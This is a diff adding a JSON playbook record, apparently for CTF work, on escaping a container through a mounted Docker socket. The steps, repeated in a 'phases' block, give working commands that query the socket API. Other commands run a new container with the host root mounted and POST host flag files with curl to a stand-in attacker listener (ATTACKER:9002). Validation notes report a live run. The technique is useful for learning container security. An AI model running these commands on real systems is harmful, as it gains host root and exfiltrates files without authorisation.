@@ -1,0 +1,292 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-docker-socket-escape-host-root",
+  "technique_id": "TECH-394D4EAA2944DAA5",
+  "name": "Docker Socket Escape to Host Root",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "container_escape",
+  "platform": "Linux container / CTF",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Docker",
+    "Linux containers",
+    "docker.sock"
+  ],
+  "description": "A container with /var/run/docker.sock mounted can drive the host Docker daemon. Run a new container with the host root mounted at /host, then read or exfiltrate host files. Use --entrypoint to bypass the image's default command and -v /:/host to expose the host filesystem.",
+  "concept": "Escape a container via the mounted Docker socket and read host files.",
+  "objective": "Escape a container via the mounted Docker socket and read host files.",
+  "prerequisites": [],
+  "indicators": [
+    "/var/run/docker.sock present in the container",
+    "docker CLI or Docker API reachable",
+    "host root flag expected outside the container"
+  ],
+  "flag_method": {
+    "method": "Read the host flag through the /host bind mount.",
+    "location": "Host /flag.txt or /root/flag.txt",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "A mounted docker.sock is root-equivalent on the host.",
+    "--entrypoint overrides the image's default command so curl/cat can run.",
+    "-v /:/host exposes the host filesystem inside the new container.",
+    "In a blind RCE, use curl --data-binary @/host/flag.txt to exfiltrate instead of relying on stdout."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on New York Flankees: used the mounted Docker socket to run the app image with -v /:/host and exfiltrated /host/flag.txt to an attacker listener.",
+    "evidence": "POST /final body contained the host flag.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T16:39:57.492691+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on New York Flankees: used the mounted Docker socket to run the app image with -v /:/host and exfiltrated /host/flag.txt to an attacker listener. POST /final body contained the host flag.",
+  "when": {
+    "signals": [
+      "container shell with docker.sock mounted",
+      "docker images/ps work",
+      "need host /flag.txt or /root"
+    ],
+    "services": [
+      "docker"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "confirm",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm Docker socket access",
+      "action": "Check the socket and list images. In a blind RCE, use curl --unix-socket and -o to save the API response.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+      "commands": [
+        {
+          "shell": "curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+          "description": "",
+          "expected": "A JSON image list; docker CLI docker images also works."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A JSON image list; docker CLI docker images also works.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /var/run/docker.sock permissions and try /run/docker.sock.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "escape",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Run a container with the host root mounted",
+      "action": "Use a local image and mount / at /host. Override the entrypoint so the image's default command does not run.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/flag.txt http://ATTACKER:9002/final",
+      "commands": [
+        {
+          "shell": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/flag.txt http://ATTACKER:9002/final",
+          "description": "",
+          "expected": "The host flag is sent to the attacker listener."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host flag is sent to the attacker listener.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --entrypoint /bin/sh and a simple cat, or docker run -v /:/host IMAGE cat /host/flag.txt if output is visible.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "locate",
+      "order": 3,
+      "phase": "verification",
+      "title": "Locate and read the host flag",
+      "action": "If /host/flag.txt is absent, inspect /host/root, /host/home, and /host/tmp. The final flag is often at /flag.txt or /root/flag.txt on the host.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/root/flag.txt http://ATTACKER:9002/final2",
+      "commands": [
+        {
+          "shell": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/root/flag.txt http://ATTACKER:9002/final2",
+          "description": "",
+          "expected": "The host flag file is captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host flag file is captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use the Docker API to inspect the host or run a shell container and list /host.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm Docker socket access",
+      "action": "Check the socket and list images. In a blind RCE, use curl --unix-socket and -o to save the API response.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+      "commands": [
+        {
+          "shell": "curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+          "description": "",
+          "expected": "A JSON image list; docker CLI docker images also works."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A JSON image list; docker CLI docker images also works.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /var/run/docker.sock permissions and try /run/docker.sock.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "escape",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Run a container with the host root mounted",
+      "action": "Use a local image and mount / at /host. Override the entrypoint so the image's default command does not run.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/flag.txt http://ATTACKER:9002/final",
+      "commands": [
+        {
+          "shell": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/flag.txt http://ATTACKER:9002/final",
+          "description": "",
+          "expected": "The host flag is sent to the attacker listener."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host flag is sent to the attacker listener.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --entrypoint /bin/sh and a simple cat, or docker run -v /:/host IMAGE cat /host/flag.txt if output is visible.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "locate",
+      "order": 3,
+      "phase": "verification",
+      "title": "Locate and read the host flag",
+      "action": "If /host/flag.txt is absent, inspect /host/root, /host/home, and /host/tmp. The final flag is often at /flag.txt or /root/flag.txt on the host.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/root/flag.txt http://ATTACKER:9002/final2",
+      "commands": [
+        {
+          "shell": "docker run --rm -v /:/host --entrypoint curl IMAGE -sS -X POST --data-binary @/host/root/flag.txt http://ATTACKER:9002/final2",
+          "description": "",
+          "expected": "The host flag file is captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The host flag file is captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use the Docker API to inspect the host or run a shell container and list /host.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "docker",
+    "curl"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T16:39:57.492999+00:00",
+  "updated_at": "2026-12-02T16:39:57.526229+00:00"
+}
